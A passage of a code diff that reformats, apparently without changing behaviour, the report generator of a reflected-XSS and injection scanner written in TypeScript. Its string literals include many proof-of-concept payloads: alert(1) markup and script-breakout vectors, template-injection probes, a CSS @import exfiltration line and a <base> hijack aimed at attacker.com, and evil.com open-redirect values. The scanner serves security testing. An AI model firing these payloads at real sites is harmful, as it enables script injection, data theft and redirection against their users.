@@ -51,15 +51,25 @@ function inertEnd(chars: string[]): { ch: string; what: string; payload: string 
 }
 
 function formatChar(ch: string): string {
-  if (ch === " ") return "`space`";
-  if (ch === "") return "`alphanumeric`";
-  if (ch === "\n") return "`\\n`";
-  if (ch === "\u2028") return "`U+2028`";
+  if (ch === " ") {
+    return "`space`";
+  }
+  if (ch === "") {
+    return "`alphanumeric`";
+  }
+  if (ch === "\n") {
+    return "`\\n`";
+  }
+  if (ch === "\u2028") {
+    return "`U+2028`";
+  }
   return `\`${ch}\``;
 }
 
 function truncate(s: string, max: number): string {
-  if (s.length <= max) return s;
+  if (s.length <= max) {
+    return s;
+  }
   return s.slice(0, max - 1) + "…";
 }
 
@@ -75,19 +85,24 @@ function hasClosingTagBreakout(chars: string[]): boolean {
 // the main assessment/payload chains so those stay readable.
 function nameOrDataBlockAssessment(canonical: string, chars: string[]): string | undefined {
   if (canonical === CONTEXT.SCRIPT_DATA_BLOCK) {
-    if (chars.includes("<") && chars.includes("/"))
+    if (chars.includes("<") && chars.includes("/")) {
       return "Script data block escape via `</script>`";
+    }
     if (chars.includes("<") && chars.includes(">")) {
       return "Template script block: `<`/`>` inject markup into the rendered template";
     }
     return "Non-executable script block reflection (needs `</script>` escape)";
   }
   if (canonical === CONTEXT.TAG_NAME) {
-    if (chars.includes("=")) return "Tag name control — element and handler injection";
+    if (chars.includes("=")) {
+      return "Tag name control — element and handler injection";
+    }
     return "Tag name reflection";
   }
   if (canonical === CONTEXT.ATTRIBUTE_NAME) {
-    if (chars.includes("=")) return "Attribute name control — event handler injection";
+    if (chars.includes("=")) {
+      return "Attribute name control — event handler injection";
+    }
     return "Attribute name reflection";
   }
   return undefined;
@@ -101,19 +116,25 @@ function nameOrDataBlockPayload(
   const sep = [" ", "/", "\t", "\n"].find((c) => chars.includes(c));
   const sepText = sep === "/" ? "/" : " ";
   if (canonical === CONTEXT.SCRIPT_DATA_BLOCK) {
-    if (chars.includes("<") && chars.includes("/")) return `</script><svg onload=alert(1)>`;
+    if (chars.includes("<") && chars.includes("/")) {
+      return `</script><svg onload=alert(1)>`;
+    }
     return chars.includes("<") && chars.includes(">") ? `<img src=x onerror=alert(1)>` : undefined;
   }
   if (canonical === CONTEXT.TAG_NAME) {
-    if (sep && chars.includes("="))
+    if (sep && chars.includes("=")) {
       return `img${sepText}src=x${sepText}onerror=alert(1)${sepText}x`;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.ATTRIBUTE_NAME) {
     const partial = context.toLowerCase().includes("(partial)");
-    if (sep && chars.includes("="))
+    if (sep && chars.includes("=")) {
       return `x${sepText}onfocus=alert(1)${sepText}autofocus${sepText}x`;
-    if (!partial && chars.includes("=")) return `onfocus=alert(1)`;
+    }
+    if (!partial && chars.includes("=")) {
+      return `onfocus=alert(1)`;
+    }
     return undefined;
   }
   return undefined;
@@ -123,7 +144,9 @@ function nameOrDataBlockPayload(
 // ("Script String (')") and it arrives, else '"' before "'".
 function breakingQuote(context: string, chars: string[]): string {
   const enclosing = /\((['"])\)/.exec(context)?.[1];
-  if (enclosing && chars.includes(enclosing)) return enclosing;
+  if (enclosing && chars.includes(enclosing)) {
+    return enclosing;
+  }
   return chars.includes('"') ? '"' : "'";
 }
 
@@ -140,7 +163,9 @@ function generateAssessment(
   const quote = breakingQuote(context, chars);
 
   const nameOrBlock = nameOrDataBlockAssessment(canonical, chars);
-  if (nameOrBlock) return nameOrBlock;
+  if (nameOrBlock) {
+    return nameOrBlock;
+  }
   if (canonical === CONTEXT.RESPONSE_SPLITTING) {
     const via = chars.length ? ` via \`${chars[0]}\`` : "";
     return context.toLowerCase().includes("headers only")
@@ -155,60 +180,97 @@ function generateAssessment(
     }
     return "JavaScript URI injection (direct XSS)";
   }
-  if (canonical === CONTEXT.URL_CONTROL) return urlControlAssessment(context);
-  if (canonical === CONTEXT.JS_SINK) return jsSinkAssessment(context, chars);
-  if (canonical === CONTEXT.CSTI) return cstiAssessment(context);
-  if (canonical === CONTEXT.SSTI) return sstiAssessment(context);
-  if (canonical === CONTEXT.CONTENT_TYPE) return contentTypeAssessment(context);
-  if (canonical === CONTEXT.CONTENT_DISPOSITION) return dispositionAssessment(context);
+  if (canonical === CONTEXT.URL_CONTROL) {
+    return urlControlAssessment(context);
+  }
+  if (canonical === CONTEXT.JS_SINK) {
+    return jsSinkAssessment(context, chars);
+  }
+  if (canonical === CONTEXT.CSTI) {
+    return cstiAssessment(context);
+  }
+  if (canonical === CONTEXT.SSTI) {
+    return sstiAssessment(context);
+  }
+  if (canonical === CONTEXT.CONTENT_TYPE) {
+    return contentTypeAssessment(context);
+  }
+  if (canonical === CONTEXT.CONTENT_DISPOSITION) {
+    return dispositionAssessment(context);
+  }
   if (canonical === CONTEXT.CHARSET_SNIFFING || canonical === CONTEXT.META_TAG) {
     return charsetMetaAssessment(context) ?? context;
   }
   if (canonical === CONTEXT.XML || canonical === CONTEXT.EVENT_STREAM) {
     return xmlSseAssessment(context) ?? context;
   }
-  if (canonical === CONTEXT.JSONP_CALLBACK) return jsonpAssessment(context) ?? context;
-  if (canonical === CONTEXT.ATTRIBUTE_CONTROL)
+  if (canonical === CONTEXT.JSONP_CALLBACK) {
+    return jsonpAssessment(context) ?? context;
+  }
+  if (canonical === CONTEXT.ATTRIBUTE_CONTROL) {
     return attributeControlAssessment(context) ?? context;
+  }
   if (canonical === CONTEXT.JS_TEMPLATE_LITERAL) {
     if (chars.includes("$") && chars.includes("{")) {
       return "Template literal expression hole injection (direct execution)";
     }
-    if (chars.includes("`")) return "Template literal breakout via backtick";
+    if (chars.includes("`")) {
+      return "Template literal breakout via backtick";
+    }
     return "JS template literal reflection";
   }
   if (canonical === CONTEXT.JS_IN_QUOTE) {
     const parts: string[] = [];
-    if (hasQuote) parts.push(`String breakout via \`${quote}\``);
+    if (hasQuote) {
+      parts.push(`String breakout via \`${quote}\``);
+    }
     // In a standalone JS response the browser never parses HTML, so "</script>" is inert.
-    if (hasLt && !isJsResponse) parts.push("script escape via `<`");
-    if (parts.length) return parts.join(", ");
+    if (hasLt && !isJsResponse) {
+      parts.push("script escape via `<`");
+    }
+    if (parts.length) {
+      return parts.join(", ");
+    }
     return "Script string reflection, no breakout chars confirmed";
   }
   if (canonical === CONTEXT.JS) {
-    if (hasLt && !isJsResponse) return "Script escape via `<`";
+    if (hasLt && !isJsResponse) {
+      return "Script escape via `<`";
+    }
     const ended = isJsResponse ? inertEnd(chars) : undefined;
-    if (ended) return `${ended.what} ended by ${formatChar(ended.ch)}: code execution`;
-    if (isJsResponse) return "Reflection in executable script position (code execution)";
+    if (ended) {
+      return `${ended.what} ended by ${formatChar(ended.ch)}: code execution`;
+    }
+    if (isJsResponse) {
+      return "Reflection in executable script position (code execution)";
+    }
     return "Script reflection, no breakout chars confirmed";
   }
   if (canonical === CONTEXT.EVENT_HANDLER) {
-    if (chars.length > 0) return "Event handler injection";
+    if (chars.length > 0) {
+      return "Event handler injection";
+    }
     return "Event handler reflection, no chars confirmed";
   }
   if (canonical === CONTEXT.IMPORT_MAP || canonical === CONTEXT.IMPORT_MAP_STRING) {
     return "Import map injection — can redirect ES module imports";
   }
   if (canonical === CONTEXT.DATA_URI) {
-    if (chars.length > 0) return "Data URI injection in src/object/embed attribute";
+    if (chars.length > 0) {
+      return "Data URI injection in src/object/embed attribute";
+    }
     return "Data URI reflection";
   }
   if (canonical === CONTEXT.ATTRIBUTE_IN_QUOTE) {
-    if (hasQuote) return `Attribute breakout via \`${quote}\``;
+    if (hasQuote) {
+      return `Attribute breakout via \`${quote}\``;
+    }
     return "Quoted attribute reflection, no quote breakout";
   }
   if (canonical === CONTEXT.ATTRIBUTE) {
-    if (chars.includes(" ")) return "Unquoted attribute injection";
+    if (chars.includes(" ")) {
+      return "Unquoted attribute injection";
+    }
     return "Unquoted attribute reflection";
   }
   if (canonical === CONTEXT.DOM_CLOBBER) {
@@ -222,39 +284,54 @@ function generateAssessment(
     return "RAWTEXT/RCDATA element reflection (requires closing tag escape)";
   }
   if (canonical === CONTEXT.SVG_CONTEXT) {
-    if (hasLt) return "SVG namespace reflection — SVG-specific event handlers available";
+    if (hasLt) {
+      return "SVG namespace reflection — SVG-specific event handlers available";
+    }
     return "SVG namespace reflection";
   }
   if (canonical === CONTEXT.MATH_CONTEXT) {
-    if (hasLt) return "MathML namespace reflection — mutation XSS vectors available";
+    if (hasLt) {
+      return "MathML namespace reflection — mutation XSS vectors available";
+    }
     return "MathML namespace reflection";
   }
   if (canonical === CONTEXT.HTML_BASE_INJECTION) {
-    if (hasLt) return "`<base>` tag injection possible — can hijack relative script/form URLs";
+    if (hasLt) {
+      return "`<base>` tag injection possible — can hijack relative script/form URLs";
+    }
     return "Early HTML reflection before relative URLs";
   }
   if (canonical === CONTEXT.HTML) {
-    if (hasLt) return "Tag injection — reflected XSS or dangling-markup exfiltration";
+    if (hasLt) {
+      return "Tag injection — reflected XSS or dangling-markup exfiltration";
+    }
     return "HTML reflection, no tag injection chars";
   }
   if (canonical === CONTEXT.HTML_COMMENT) {
     return "HTML comment reflection";
   }
   if (canonical === CONTEXT.CSS || canonical === CONTEXT.CSS_IN_QUOTE) {
-    if (chars.includes("@"))
+    if (chars.includes("@")) {
       return "CSS injection with @-rule support (data exfiltration via @import)";
+    }
     return "Style injection";
   }
   if (canonical === CONTEXT.JSON_STRUCTURE) {
-    if (hasLt && chars.includes("/"))
+    if (hasLt && chars.includes("/")) {
       return "`</script>` breakout from JSON script block — full XSS";
-    if (hasLt) return "JSON script block with `<` — tag injection after breakout";
+    }
+    if (hasLt) {
+      return "JSON script block with `<` — tag injection after breakout";
+    }
     return "JSON structure injection";
   }
   if (canonical === CONTEXT.JSON_STRING) {
-    if (hasLt && chars.includes("/"))
+    if (hasLt && chars.includes("/")) {
       return "`</script>` breakout from JSON script block — full XSS";
-    if (hasLt) return "JSON script block with `<` — tag injection after breakout";
+    }
+    if (hasLt) {
+      return "JSON script block with `<` — tag injection after breakout";
+    }
     return "JSON string reflection (escaped)";
   }
   if (canonical === CONTEXT.RESPONSE_HEADER || headers?.length) {
@@ -267,7 +344,9 @@ function generateAssessment(
         ? "Cookie injection"
         : "Set-Cookie value reflection (no breakout)";
     }
-    if (hdrLower.includes("content-security-policy")) return "CSP bypass";
+    if (hdrLower.includes("content-security-policy")) {
+      return "CSP bypass";
+    }
     if (hdrLower.includes("access-control-allow-origin")) {
       return "CORS misconfiguration";
     }
@@ -278,7 +357,9 @@ function generateAssessment(
 
 function urlControlAssessment(context: string): string {
   const parsed = parseUrlControlLabel(context);
-  if (!parsed) return "URL control";
+  if (!parsed) {
+    return "URL control";
+  }
   const what = /\((.+)\)$/.exec(context)?.[1] ?? "URL";
   if (parsed.position === "host") {
     return (
@@ -303,7 +384,9 @@ const SERVER_DECODING: Record<Exclude<ServerDecoder, CaseFold>, string> = {
 };
 
 function serverDecodingLine(decoder: ServerDecoder): string {
-  if (decoder === "lower") return "**Server case:** the value reflects lower-cased\n";
+  if (decoder === "lower") {
+    return "**Server case:** the value reflects lower-cased\n";
+  }
   if (decoder === "upper") {
     return (
       "**Server case:** the value reflects upper-cased: script must do without lowercase " +
@@ -323,7 +406,9 @@ const ALERT_AS_REFERENCES = "&#97;&#108;&#101;&#114;&#116;";
 // (an event handler or a javascript: URL) written as numeric character references. A value
 // that already sits in such an attribute has every `alert` written so.
 function caseSafe(payload: string, decoder: ServerDecoder | undefined, context: string): string {
-  if (decoder !== "upper") return payload;
+  if (decoder !== "upper") {
+    return payload;
+  }
   const canonical = toCanonical(context);
   const inAttribute = canonical === CONTEXT.JS_URI || canonical === CONTEXT.EVENT_HANDLER;
   const alert = inAttribute ? /()alert\(/g : /(\bon[a-z]+=|javascript:)alert\(/gi;
@@ -364,7 +449,9 @@ function variantsTable(variants: Variants): string {
   const rows = Object.entries(variants).flatMap(([ch, forms]) =>
     forms.map((v) => `| ${tableCode(ch)} | ${tableCode(v.form)} | ${v.via} | ${v.layer} |`),
   );
-  if (!rows.length) return "";
+  if (!rows.length) {
+    return "";
+  }
   return (
     "\n**Encodings that got through:**\n\n| Char | Form | Encoding | Decoded by |\n" +
     `|---|---|---|---|\n${rows.join("\n")}\n`
@@ -384,15 +471,23 @@ function angularSinkAssessment(sink: string, context: string, chars: string[]): 
       `AngularJS before 1.6 needs a sandbox escape for its version`
     );
   }
-  if (tier === "medium") return `${evaluated}, but only part of a call chain arrives`;
-  if (sink.endsWith("$interpolate")) return `${evaluated}, but no \`{{\` arrives (gadget)`;
+  if (tier === "medium") {
+    return `${evaluated}, but only part of a call chain arrives`;
+  }
+  if (sink.endsWith("$interpolate")) {
+    return `${evaluated}, but no \`{{\` arrives (gadget)`;
+  }
   return `${evaluated}, but no call or property access char arrives (gadget)`;
 }
 
 function angularSinkPayload(context: string, chars: string[]): string | undefined {
-  if (jsSinkSeverity(context, chars) !== "high") return undefined;
+  if (jsSinkSeverity(context, chars) !== "high") {
+    return undefined;
+  }
   const expression = /\(\$interpolate/.test(context) ? `{{${ANGULAR_ALERT}}}` : ANGULAR_ALERT;
-  if (!/, quoted\)$/i.test(context)) return expression;
+  if (!/, quoted\)$/i.test(context)) {
+    return expression;
+  }
   const quote = arrivesAs(chars, '"') ? '"' : "'";
   return `${quote}-${expression}-${quote}`;
 }
@@ -417,32 +512,49 @@ function jsSinkAssessment(context: string, chars: string[]): string {
     if (jsSinkSeverity(context, chars) !== "critical") {
       return `Script string is executed by ${sink}, but no quote or call char arrives (gadget)`;
     }
-    if (!/, quoted\)$/i.test(context)) return `Script string is executed as code by ${sink}`;
+    if (!/, quoted\)$/i.test(context)) {
+      return `Script string is executed as code by ${sink}`;
+    }
     return `Script string is executed by ${sink}; its quote is breakable (${shown})`;
   }
-  if (/sink, host/i.test(context)) return `Script string sets the host of the ${sink} navigation`;
+  if (/sink, host/i.test(context)) {
+    return `Script string sets the host of the ${sink} navigation`;
+  }
   const variant = chars.find((c) => SCHEME_VARIANTS.includes(c));
-  if (variant)
+  if (variant) {
     return `Script string starts the ${sink} URL: ${inCode(variant)} runs as javascript:`;
+  }
   return `Script string reaches the ${sink} URL, no scheme or host control (gadget)`;
 }
 
 function jsSinkPayload(context: string, chars: string[]): string | undefined {
   if (/html sink/i.test(context)) {
-    if (arrivesAs(chars, "<")) return `<img src=x onerror=alert(1)>`;
-    if (jsSinkSeverity(context, chars) !== "high") return undefined;
+    if (arrivesAs(chars, "<")) {
+      return `<img src=x onerror=alert(1)>`;
+    }
+    if (jsSinkSeverity(context, chars) !== "high") {
+      return undefined;
+    }
     const quote = arrivesAs(chars, '"') ? '"' : "'";
     return `${quote} tabindex=1 autofocus onfocus=alert(1) x=${quote}`;
   }
   const sink = /\(([^,)]+)/.exec(context)?.[1] ?? "";
-  if (/code sink/i.test(context) && isAngularSink(sink)) return angularSinkPayload(context, chars);
+  if (/code sink/i.test(context) && isAngularSink(sink)) {
+    return angularSinkPayload(context, chars);
+  }
   if (/code sink/i.test(context)) {
-    if (jsSinkSeverity(context, chars) !== "critical") return undefined;
-    if (!/, quoted\)$/i.test(context)) return `alert(1)`;
+    if (jsSinkSeverity(context, chars) !== "critical") {
+      return undefined;
+    }
+    if (!/, quoted\)$/i.test(context)) {
+      return `alert(1)`;
+    }
     const quote = arrivesAs(chars, '"') ? '"' : "'";
     return `${quote}-alert(1)-${quote}`;
   }
-  if (/sink, host/i.test(context)) return `//attacker.example/`;
+  if (/sink, host/i.test(context)) {
+    return `//attacker.example/`;
+  }
   const variant = chars.find((c) => SCHEME_VARIANTS.includes(c));
   return variant ? `${variant}alert(1)` : undefined;
 }
@@ -503,22 +615,31 @@ function dispositionAssessment(context: string): string {
       "reflected file download"
     );
   }
-  if (l.includes("(type)"))
+  if (l.includes("(type)")) {
     return "The disposition type is controlled, but the body carries no markup (gadget)";
+  }
   return "The saved file's name is controlled, but nothing is echoed in the body (gadget)";
 }
 
 function dispositionPayload(context: string): string | undefined {
   const l = context.toLowerCase();
-  if (l.includes("(type, body markup)")) return "inline";
-  if (l.includes("(filename, body reflection)")) return "setup.bat";
+  if (l.includes("(type, body markup)")) {
+    return "inline";
+  }
+  if (l.includes("(filename, body reflection)")) {
+    return "setup.bat";
+  }
   return undefined;
 }
 
 function contentTypePayload(context: string): string | undefined {
   const l = context.toLowerCase();
-  if (l.includes("(mime")) return "text/html";
-  if (l.includes("(charset, body reflection)")) return "ISO-2022-JP";
+  if (l.includes("(mime")) {
+    return "text/html";
+  }
+  if (l.includes("(charset, body reflection)")) {
+    return "ISO-2022-JP";
+  }
   return undefined;
 }
 
@@ -540,20 +661,35 @@ function sstiAssessment(context: string): string {
 // A follow-up that narrows the engine family. Jinja2 repeats the string, Twig multiplies.
 function sstiPayload(context: string): string | undefined {
   const syntax = syntaxOfLabel(context);
-  if (!syntax) return undefined;
-  if (syntax.open === "{{") return `{{7*'7'}}`;
+  if (!syntax) {
+    return undefined;
+  }
+  if (syntax.open === "{{") {
+    return `{{7*'7'}}`;
+  }
   return syntax.open === "<%=" ? `<%= 7*7 %>` : `${syntax.open}7*7${syntax.close}`;
 }
 
 function cstiPayload(context: string): string | undefined {
   const l = context.toLowerCase();
-  if (l.includes("underscore/ejs")) return `<% alert(1) %>`;
-  if (l.startsWith("client-side template injection"))
+  if (l.includes("underscore/ejs")) {
+    return `<% alert(1) %>`;
+  }
+  if (l.startsWith("client-side template injection")) {
     return `{{constructor.constructor('alert(1)')()}}`;
-  if (l.startsWith("bootstrap html data attribute")) return `<img src=x onerror=alert(1)>`;
-  if (!l.startsWith("framework directive")) return undefined;
-  if (l.includes(", angularjs)")) return `constructor.constructor('alert(1)')()`;
-  if (l.includes(", knockout)")) return `text: alert(1)`;
+  }
+  if (l.startsWith("bootstrap html data attribute")) {
+    return `<img src=x onerror=alert(1)>`;
+  }
+  if (!l.startsWith("framework directive")) {
+    return undefined;
+  }
+  if (l.includes(", angularjs)")) {
+    return `constructor.constructor('alert(1)')()`;
+  }
+  if (l.includes(", knockout)")) {
+    return `text: alert(1)`;
+  }
   return `alert(1)`;
 }
 
@@ -626,18 +762,33 @@ function generateTestPayload(
     const variant = chars.find((c) => SCHEME_VARIANTS.includes(c));
     return variant ? `${variant}alert(1)` : `alert(1)//`;
   }
-  if (canonical === CONTEXT.JS_SINK) return jsSinkPayload(context, chars);
-  if (canonical === CONTEXT.CSTI) return cstiPayload(context);
-  if (canonical === CONTEXT.SSTI) return sstiPayload(context);
-  if (canonical === CONTEXT.CONTENT_TYPE) return contentTypePayload(context);
-  if (canonical === CONTEXT.CONTENT_DISPOSITION) return dispositionPayload(context);
+  if (canonical === CONTEXT.JS_SINK) {
+    return jsSinkPayload(context, chars);
+  }
+  if (canonical === CONTEXT.CSTI) {
+    return cstiPayload(context);
+  }
+  if (canonical === CONTEXT.SSTI) {
+    return sstiPayload(context);
+  }
+  if (canonical === CONTEXT.CONTENT_TYPE) {
+    return contentTypePayload(context);
+  }
+  if (canonical === CONTEXT.CONTENT_DISPOSITION) {
+    return dispositionPayload(context);
+  }
   if (canonical === CONTEXT.CHARSET_SNIFFING || canonical === CONTEXT.META_TAG) {
     return charsetMetaPayload(context);
   }
-  if (canonical === CONTEXT.XML || canonical === CONTEXT.EVENT_STREAM)
+  if (canonical === CONTEXT.XML || canonical === CONTEXT.EVENT_STREAM) {
     return xmlSsePayload(context);
-  if (canonical === CONTEXT.JSONP_CALLBACK) return jsonpPayload(context);
-  if (canonical === CONTEXT.ATTRIBUTE_CONTROL) return attributeControlPayload(context);
+  }
+  if (canonical === CONTEXT.JSONP_CALLBACK) {
+    return jsonpPayload(context);
+  }
+  if (canonical === CONTEXT.ATTRIBUTE_CONTROL) {
+    return attributeControlPayload(context);
+  }
   if (canonical === CONTEXT.URL_CONTROL) {
     const parsed = parseUrlControlLabel(context);
     if (parsed?.position === "host") {
@@ -646,9 +797,15 @@ function generateTestPayload(
     return parsed?.position === "path" ? `../../` : undefined;
   }
   if (canonical === CONTEXT.JS_TEMPLATE_LITERAL) {
-    if (chars.includes("$") && chars.includes("{")) return `\${alert(1)}`;
-    if (chars.includes("`") && hasLt && !isJsResponse) return `\`</script><svg onload=alert(1)>`;
-    if (chars.includes("`")) return `\`-alert(1)-\``;
+    if (chars.includes("$") && chars.includes("{")) {
+      return `\${alert(1)}`;
+    }
+    if (chars.includes("`") && hasLt && !isJsResponse) {
+      return `\`</script><svg onload=alert(1)>`;
+    }
+    if (chars.includes("`")) {
+      return `\`-alert(1)-\``;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.JS_IN_QUOTE) {
@@ -657,19 +814,31 @@ function generateTestPayload(
     if (hasQuote && hasLt && !isJsResponse) {
       return `${quote}</script><svg onload=alert(1)>`;
     }
-    if (hasQuote) return `${quote}-alert(1)-${quote}`;
-    if (hasLt && !isJsResponse) return `</script><svg onload=alert(1)>`;
+    if (hasQuote) {
+      return `${quote}-alert(1)-${quote}`;
+    }
+    if (hasLt && !isJsResponse) {
+      return `</script><svg onload=alert(1)>`;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.JS) {
-    if (hasLt && !isJsResponse) return `</script><svg onload=alert(1)>`;
+    if (hasLt && !isJsResponse) {
+      return `</script><svg onload=alert(1)>`;
+    }
     const ended = isJsResponse ? inertEnd(chars) : undefined;
-    if (ended) return ended.payload;
-    if (isJsResponse) return `;alert(1)//`;
+    if (ended) {
+      return ended.payload;
+    }
+    if (isJsResponse) {
+      return `;alert(1)//`;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.EVENT_HANDLER) {
-    if (chars.length > 0) return `)-alert(1)-(`;
+    if (chars.length > 0) {
+      return `)-alert(1)-(`;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.IMPORT_MAP || canonical === CONTEXT.IMPORT_MAP_STRING) {
@@ -685,7 +854,9 @@ function generateTestPayload(
     return undefined;
   }
   if (canonical === CONTEXT.ATTRIBUTE) {
-    if (chars.includes(" ")) return `x onfocus=alert(1) autofocus`;
+    if (chars.includes(" ")) {
+      return `x onfocus=alert(1) autofocus`;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.RAWTEXT_ELEMENT) {
@@ -696,27 +867,39 @@ function generateTestPayload(
     return undefined;
   }
   if (canonical === CONTEXT.SVG_CONTEXT) {
-    if (hasLt) return `<animate onbegin=alert(1)>`;
+    if (hasLt) {
+      return `<animate onbegin=alert(1)>`;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.MATH_CONTEXT) {
-    if (hasLt) return `</math><img src=x onerror=alert(1)>`;
+    if (hasLt) {
+      return `</math><img src=x onerror=alert(1)>`;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.HTML_BASE_INJECTION) {
-    if (hasLt) return `<base href="https://attacker.com/">`;
+    if (hasLt) {
+      return `<base href="https://attacker.com/">`;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.HTML) {
-    if (hasLt) return `<img src=x onerror=alert(1)>`;
+    if (hasLt) {
+      return `<img src=x onerror=alert(1)>`;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.JSON_STRING || canonical === CONTEXT.JSON_STRUCTURE) {
-    if (hasLt && chars.includes("/")) return `</script><svg onload=alert(1)>`;
+    if (hasLt && chars.includes("/")) {
+      return `</script><svg onload=alert(1)>`;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.CSS || canonical === CONTEXT.CSS_IN_QUOTE) {
-    if (chars.includes("@")) return `@import url(https://attacker.com/exfil.css)`;
+    if (chars.includes("@")) {
+      return `@import url(https://attacker.com/exfil.css)`;
+    }
     return undefined;
   }
   if (canonical === CONTEXT.RESPONSE_HEADER || headers?.length) {
@@ -737,7 +920,9 @@ function generateTestPayload(
 // A path redirect is proved by a segment that starts "/": the path then starts "//", and a
 // redirect that copies it along (an added trailing "/") is protocol-relative.
 function pathRedirectNote(param: AnalyzedReflectedParameter): string {
-  if (param.source !== "Path" || !param.redirectTest?.startsWith("/")) return "";
+  if (param.source !== "Path" || !param.redirectTest?.startsWith("/")) {
+    return "";
+  }
   return (
     ": a segment starting `/` makes the path start `//`, and the redirect copies it as a" +
     " protocol-relative URL (the dot percent-encoded: the browser decodes it in the host)"
@@ -759,7 +944,9 @@ function redirectTestPayload(
       return ".evil.com";
     case "subdomain": {
       const breakouts = getSubdomainBreakoutChars(chars);
-      if (breakouts.length > 0) return `evil.com${breakouts[0]}`;
+      if (breakouts.length > 0) {
+        return `evil.com${breakouts[0]}`;
+      }
       return "evil";
     }
     case "userinfo": {
@@ -780,13 +967,17 @@ function redirectTestPayload(
 }
 
 function buildSnippets(matches: Array<[number, number]>, body: string, maxSnippets = 3): string[] {
-  if (!body) return [];
+  if (!body) {
+    return [];
+  }
   const snippets: string[] = [];
   const limit = Math.min(matches.length, maxSnippets);
   for (let i = 0; i < limit; i++) {
     const [start, end] = matches[i]!;
     // An empty match stands for a reflection with no position (an encoded-only echo).
-    if (start === end) continue;
+    if (start === end) {
+      continue;
+    }
     const lo = Math.max(0, start - 40);
     const hi = Math.min(body.length, end + 40);
     const prefix = lo > 0 ? "..." : "";
@@ -801,7 +992,9 @@ function buildSnippets(matches: Array<[number, number]>, body: string, maxSnippe
 // A paren-free call: an arrow function run by a string conversion, as its toString.
 function parenFreeCall(chars: string[], conversion: string): string | undefined {
   const needed = PAREN_FREE_CHARS.filter((c) => c !== "/" && c !== "*");
-  if (!needed.every((c) => chars.includes(c))) return undefined;
+  if (!needed.every((c) => chars.includes(c))) {
+    return undefined;
+  }
   const gap = chars.includes("/") && chars.includes("*") ? "/**/" : " ";
   return (
     `define \`x=x=>{throw${gap}onerror=alert,1}\`, set \`toString=x\`, then run it with ` +
@@ -819,11 +1012,15 @@ function jsTrapReport(
   const trap = param.jsTrap;
   const chars = reportedChars(param);
   const trappable = canonical === CONTEXT.JS_URI || canonical === CONTEXT.EVENT_HANDLER;
-  if (!trap || !trappable) return undefined;
+  if (!trap || !trappable) {
+    return undefined;
+  }
   const where = canonical === CONTEXT.JS_URI ? "javascript: URL" : "event handler";
   const lineBreak = canonical === CONTEXT.JS_URI ? "%0A" : "&#10;";
   const comment = trap === "comment";
-  if (!chars.includes(comment ? "\n" : trap)) return undefined;
+  if (!chars.includes(comment ? "\n" : trap)) {
+    return undefined;
+  }
   const assessment = comment
     ? `Value sits in a // comment of the JS the ${where} runs; a line break ends it`
     : `Value sits in a ${trap}-quoted string of the JS the ${where} runs; ` +
@@ -854,14 +1051,17 @@ export function generateReport(param: AnalyzedReflectedParameter, responseBody?:
   let out = `### ${param.name} · ${pretty} · ${tier}\n`;
 
   const meta: string[] = [];
-  if (param.source)
+  if (param.source) {
     meta.push(`**Source:** ${param.source === "BodyJsonRaw" ? "Body" : param.source}`);
+  }
   if (param.value != null) {
     meta.push(`**Value:** \`${truncate(param.value, 60)}\``);
   }
   meta.push(status);
   meta.push(`${count} reflection${count === 1 ? "" : "s"}`);
-  if (param.gadget) meta.push(`**Gadget:** \`${param.gadget}\``);
+  if (param.gadget) {
+    meta.push(`**Gadget:** \`${param.gadget}\``);
+  }
   out += meta.join(" · ") + "\n";
 
   if (param.otherContexts) {
@@ -873,20 +1073,26 @@ export function generateReport(param: AnalyzedReflectedParameter, responseBody?:
         return c > 1 ? `${label} ×${c}` : label;
       })
       .join(", ");
-    if (others) out += `Also in: ${others}\n`;
+    if (others) {
+      out += `Also in: ${others}\n`;
+    }
   }
 
   if (param.headers?.length) {
     out += `**Headers:** ${param.headers.join(", ")}\n`;
   }
 
-  if (param.serverDecodes) out += serverDecodingLine(param.serverDecodes);
+  if (param.serverDecodes) {
+    out += serverDecodingLine(param.serverDecodes);
+  }
 
   const shownChars = reportedChars(param);
   if (shownChars.length) {
     out += `\n**Reflected chars:** ${shownChars.map(formatChar).join(" ")}\n`;
   }
-  if (param.variants) out += variantsTable(param.variants);
+  if (param.variants) {
+    out += variantsTable(param.variants);
+  }
   if (param.refusedForms) {
     out +=
       `\n**Refused forms:** ${param.refusedForms} encoded form` +
@@ -920,7 +1126,9 @@ export function generateReport(param: AnalyzedReflectedParameter, responseBody?:
     caseSafe(inAlternateForms(payload, param.variants), param.serverDecodes, param.context);
   const quoteParts = [assessment];
   const lead = param.probedAfterValue ?? "";
-  if (shownPayload) quoteParts.push(`Test: \`${lead}${shownPayload}\``);
+  if (shownPayload) {
+    quoteParts.push(`Test: \`${lead}${shownPayload}\``);
+  }
   out += `\n> ${quoteParts.join(". ")}\n`;
   if (param.probedAfterValue !== undefined) {
     out +=
@@ -993,8 +1201,12 @@ export function buildRequestContextLine(ctx: RequestContext): string {
     const ct = ctx.contentType.split(";")[0]!.trim();
     parts.push(`\`${ct}\``);
   }
-  if (!ctx.csp) parts.push("No CSP");
-  if (!ctx.xcto) parts.push("No X-Content-Type-Options");
+  if (!ctx.csp) {
+    parts.push("No CSP");
+  }
+  if (!ctx.xcto) {
+    parts.push("No X-Content-Type-Options");
+  }
   return parts.join(" · ");
 }
 
@@ -1014,14 +1226,18 @@ function decodeEvidence(enc: string): string | undefined {
     "&quot;": '"',
     "&#39;": "'",
   };
-  if (entityMap[enc]) return entityMap[enc];
+  if (entityMap[enc]) {
+    return entityMap[enc];
+  }
   return undefined;
 }
 
 export function buildEncodedSignalsSection(
   encodedSignals: EncodedSignalEntry[] | undefined,
 ): string {
-  if (!encodedSignals?.length) return "";
+  if (!encodedSignals?.length) {
+    return "";
+  }
   const merged = mergeEncodedSignals(encodedSignals);
   let out = "#### Encoded reflections (informational)\n";
   for (const { name, contexts, evidence, count } of merged.values()) {
@@ -1077,14 +1293,18 @@ function headerVulnLabel(param: AnalyzedReflectedParameter): string | undefined 
     }
   }
   const chars = param.aggressive ?? [];
-  if (names.has("set-cookie") && chars.includes(";")) return "Cookie Injection";
